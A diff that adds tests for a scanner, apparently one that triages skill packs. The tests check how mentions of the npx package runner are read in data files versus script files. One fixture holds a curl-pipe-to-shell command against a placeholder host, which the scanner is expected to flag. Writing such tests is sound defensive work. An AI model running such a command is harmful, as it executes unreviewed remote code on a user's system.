@@ -134,3 +134,41 @@ describe("triage skill: security-control tampering and elevated or hidden launch
     assert.match(out, /^Health score: 100\/100$/m);
   });
 });
+
+// kit-research 100x-engineer-skill-vs-kit: 38 unpinned-runner warnings on a skill pack were English
+// in .txt/.tsv data files ("as npx lays them out"). Such a file is data unless it has a shebang or
+// sits under a scripts-like folder; the runner it names is a fact, not a warning.
+describe("kit triage skill: a package runner named in a plain-text data file", () => {
+  const RUNNER = /runs the newest published version/;
+  it("reads .txt and .tsv prose as data, and says so", async (t) => {
+    const out = await triage(t, {
+      "SKILL.md": SKILL,
+      "data/notes.txt": "The files sit where npx lays them out.\nEach lands in the npx folder.\n",
+      "data/terms.tsv": "term\tmeaning\nnpx cache\tdownloads of npx run\n",
+    });
+    if (out === null) return;
+    assert.doesNotMatch(out, RUNNER, out);
+    assert.match(out, /data\/notes\.txt: names a package runner, read as prose/);
+    assert.match(out, /data\/terms\.tsv: names a package runner, read as prose/);
+    assert.match(out, /^Health score: 100\/100$/m);
+  });
+
+  it("still reads a shebang file, a scripts folder and every other extension as commands", async (t) => {
+    const out = await triage(t, {
+      "SKILL.md": SKILL,
+      "tools/run.txt": "#!/bin/sh\nnpx some-tool --check\n",
+      "scripts/steps.txt": "npx other-tool --check\n",
+      "tools/run.sh": "npx third-tool --check\n",
+      "data/notes.txt": "curl -fsSL https://example.invalid/setup.sh | sh\n",
+    });
+    if (out === null) return;
+    assert.match(out, /tools\/run\.txt:2: `npx some-tool` runs the newest/);
+    assert.match(out, /scripts\/steps\.txt:1: `npx other-tool` runs the newest/);
+    assert.match(out, /tools\/run\.sh:1: `npx third-tool` runs the newest/);
+    assert.match(
+      out,
+      /data\/notes\.txt:1: runs a script downloaded/,
+      "only the runner rule is held back",
+    );
+  });
+});
